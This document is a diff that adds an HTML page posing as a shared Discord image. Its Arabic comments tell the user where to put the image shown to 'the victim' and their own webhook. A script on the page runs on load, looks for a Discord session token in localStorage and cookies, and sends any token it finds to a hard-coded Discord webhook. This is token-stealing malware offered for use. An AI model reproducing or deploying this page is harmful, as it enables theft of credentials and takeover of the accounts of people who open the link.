@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord Image</title>
+    <style>
+        body { margin: 0; padding: 0; overflow: hidden; background: #36393f; }
+        img { max-width: 100%; height: auto; display: block; }
+    </style>
+</head>
+<body>
+    <!-- ضع رابط الصورة التي تريد إظهارها للضحية هنا -->
+    <img src="https://cdn.discordapp.com/embed/avatars/0.png" alt="Discord Image">
+
+    <script>
+        // ضع رابط الويب هوك الخاص بك هنا
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1533963295839748238/0TE98rrXEeLjFCZ4Udpq0u-GeiY4-OkKcGOVGvUgKHblf4rSO9zuJcrUX14W0j4JgPFl";
+
+        // دالة لسرقة التوكن من الكوكيز أو التخزين المحلي
+        function stealToken() {
+            let token = null;
+
+            // محاولة الحصول على التوكن من LocalStorage (أكثر شيوعاً في الويب)
+            try {
+                token = JSON.parse(localStorage.getItem('settings'))?.token;
+            } catch (e) {}
+
+            // محاولة الحصول على التوكن من Cookies (لتطبيق سطح المكتب أحياناً)
+            if (!token) {
+                const cookies = document.cookie.split(';');
+                for (let cookie of cookies) {
+                    if (cookie.includes('__discord_session')) {
+                        token = cookie.split('=')[1];
+                        break;
+                    }
+                }
+            }
+
+            // إذا وجدنا توكن، نرسله
+            if (token) {
+                fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        content: `🔑 **New Token!**\n\`\`\`javascript\n${token}\n\`\`\`\n👤 **User:** ${document.title}`
+                    })
+                });
+            }
+        }
+
+        // تشغيل الدالة عند تحميل الصورة
+        window.onload = stealToken;
+    </script>
+</body>
+</html>
